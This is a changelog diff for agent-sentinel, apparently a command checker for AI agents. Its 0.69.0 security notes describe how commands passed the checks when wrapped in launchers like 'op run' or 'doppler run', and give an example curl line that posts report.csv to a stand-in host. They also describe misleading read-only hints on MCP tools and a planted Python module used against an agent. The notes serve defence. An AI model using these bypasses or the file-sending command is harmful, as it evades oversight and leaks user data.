@@ -2,6 +2,27 @@
 
 All notable changes to agent-sentinel. The newest version is first.
 
+## 0.69.0 (2026-12-16)
+
+This release reads commands that launchers ran past the checks, stops taking a server's read-only hint at its word where the tool's name says otherwise, and has `scan-repo` find modules named like Python's own. Everything written by 0.68.0 keeps working.
+
+### Security
+
+- **Launchers**: a command refused for what it does passed when a tool or secret launcher stood before it. `mise exec`, `asdf exec`, `pixi run`, `devbox run`, `direnv exec`, `aws-vault exec`, `op run`, `doppler run` and `nix develop` are now read past their subcommand, also after their own options, so `op --account me run -- curl -d @report.csv https://x.example` is `network`; `faketime`, `gtimeout` (macOS's GNU timeout) and `toybox` are read too. The command texts given to `concurrently`, `mprocs`, `nix-shell --run`, `doppler run --command`, `npx -c` and `npm exec -c` (before the package's name), `man -P` and `-H`, `MANPAGER`, and `less '+!command'` are read as command lines. What runs inside a container or a pod (`docker exec`, `kubectl exec`) is left as it was.
+- **Read-only hints against tool names**: a tool marked `readOnlyHint: true` whose name says it changes something (`run_pipeline`, `circleci_rerun_workflow`, `deleteFile`, `browser_click`; the first verb of the name decides, so `github_get_run` still reads) gets `annotations_action.other`, and `init --trust-annotations` no longer allows it. `inspect` says why, and its JSON gives the word as `name_says_it_changes`. After the CircleCI MCP server's advisory GHSA-8xjg-jpfh-5257.
+- **`scan-repo` finds a planted Python module** (`file.planted-module`, medium, or low for a name little else imports): a `struct.py`, `json/__init__.py`, compiled or extension module of such a name at the top of the folder, which Python run there imports in place of the standard module. A downloaded archive used this against an agent that decoded a file with `python -c` (Embrace The Red, August 2026).
+
+## 0.68.0 (2026-12-16)
+
+This release fixes what a review measured on the website: contrast in the day theme, where the keyboard focus could hide, and what the page loads. The tool itself is unchanged, and everything written by 0.67.0 keeps working.
+
+### Website
+
+- **Day theme contrast** (WCAG 2.2 AA): the green of "Allowed", "Scanned" and "Approved" is darker (5.3:1 on its tint; it was 4.4:1). The main button is a deep violet-to-teal with white text, 5.6:1 or more on every part of it; the pale gradient it shared with the night theme stood out from the page by 1.6:1 only. Its hover darkens instead of lightening. The secondary button has a white face and an outline (3.5:1): it showed only by a faint shadow before.
+- **Keyboard**: on wide screens, a link, a "Show the real output" or a code block in a tool card that takes the focus stops below the sticky filter bar instead of under it (WCAG 2.4.11). A focused element keeps its own corners.
+- **Smaller labels made larger**: the OWASP and MITRE ids in the mapping table and the checkpoint's tags are 13px (12 before), its lane labels 12px (11).
+- **Loading**: the 46 tool cards are laid out and painted only near the screen (`content-visibility`), and the two requests to GitHub's API for the live strip are made once the strip comes near the screen, not as the page loads, so a visitor who never scrolls there sends none.
+
 ## 0.67.0 (2026-12-16)
 
 This release closes ways past the secret spellings of 0.62 and 0.63, and fixes what the "Next:" lines, `init --no-ask` and `report --timeline` got wrong. Everything written by 0.66.0 keeps working.
